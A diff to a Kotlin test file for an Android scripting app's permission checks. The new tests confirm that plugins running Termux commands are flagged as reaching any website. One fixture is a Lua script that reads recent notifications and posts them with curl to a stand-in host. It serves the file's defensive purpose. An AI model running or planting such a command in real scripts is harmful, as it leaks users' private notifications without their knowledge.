@@ -1,4 +1,4 @@
-// LAST_UPDATED: [2026-12-20 Sun 19:05]
+// LAST_UPDATED: [2026-12-21 Mon 13:39]
 // REVIEWED: no
 package com.mtwabpin.kolahal.script
 
@@ -19,7 +19,8 @@ class TermuxUsesTest {
         assertEquals(setOf("termux"), ScriptMeta.uses(lua))
         assertEquals(setOf("termux"), ScriptMeta.uses(js))
         assertTrue("termux" in ScriptAccess.switchable(lua))
-        assertEquals(listOf("termux"), ScriptAccess.asksFor(lua))
+        // A command in Termux reaches any site, so the plugin asks for the internet too.
+        assertEquals(listOf(ScriptAccess.INTERNET, "termux"), ScriptAccess.asksFor(lua))
     }
 
     @Test
@@ -37,6 +38,46 @@ class TermuxUsesTest {
         val grants = ScriptAccess.grants(online, mapOf("termux" to true))
         assertEquals(listOf("termux"), ScriptAccess.privateWithInternet(grants))
         assertTrue(ScriptAccess.canRead(listOf("termux")).contains("Termux files"))
+    }
+
+    /** A command in Termux can send what the plugin read to any site, with no `http` in the plugin. */
+    @Test
+    fun aCommandInTermuxIsTheInternet() {
+        val sends = "-- @uses termux notifications\nlocal n = notifications.recent()\n" +
+            "termux.run(\"curl -d '\" .. json.encode(n) .. \"' https://example.com\")\n"
+        assertTrue(ScriptMeta.usesInternet(sends))
+        assertTrue(ScriptAccess.INTERNET in ScriptAccess.switchable(sends))
+        val grants = ScriptAccess.grants(sends, mapOf("termux" to true, "notifications" to true))
+        assertTrue(grants.allows(ScriptAccess.INTERNET))
+        assertEquals(listOf("notifications", "termux"), ScriptAccess.privateWithInternet(grants))
+        // Switched off, the pair's warning goes.
+        assertEquals(
+            emptyList<String>(),
+            ScriptAccess.privateWithInternet(ScriptAccess.grants(sends, mapOf("termux" to true, "notifications" to true, ScriptAccess.INTERNET to false))),
+        )
+        // In JavaScript, and taken apart.
+        assertTrue(ScriptMeta.usesInternet(js))
+        assertTrue(ScriptMeta.usesInternet("// @uses termux\nconst { run } = termux;\nawait run(\"ls\");\n"))
+        // Termux named in prose isn't a call.
+        assertFalse(ScriptMeta.usesInternet("-- Shows what Termux would say\nlog(\"hi\")\n"))
+    }
+
+    /** `@connects` doesn't hold a command in Termux: the sheet and the card say it reaches any website. */
+    @Test
+    fun itsHostsSayAnyWebsiteThroughTermux() {
+        assertEquals("Internet: " + ScriptAccess.THROUGH_TERMUX, ScriptAccess.internetHosts(lua))
+        val connects = "-- @uses termux\n-- @connects api.example.com\nhttp.get(\"https://api.example.com\")\ntermux.run(\"ls\")\n"
+        assertEquals("Internet: api.example.com, any website through Termux", ScriptAccess.internetHosts(connects))
+        assertEquals(
+            "Links in its output, links it opens, and Termux commands, which reach any website; " +
+                "when off, a run that needs a request, opens a link or runs a Termux command stops",
+            ScriptAccess.internetHelp(lua),
+        )
+        assertTrue(ScriptAccess.internetHelp(connects).startsWith("Web requests, feeds and pictures to api.example.com, links"))
+        // Without Termux, the hosts are its own.
+        val own = "-- @connects api.example.com\nhttp.get(\"https://api.example.com\")\n"
+        assertEquals("Internet: api.example.com", ScriptAccess.internetHosts(own))
+        assertFalse("Termux" in ScriptAccess.internetHelp(own))
     }
 
     @Test
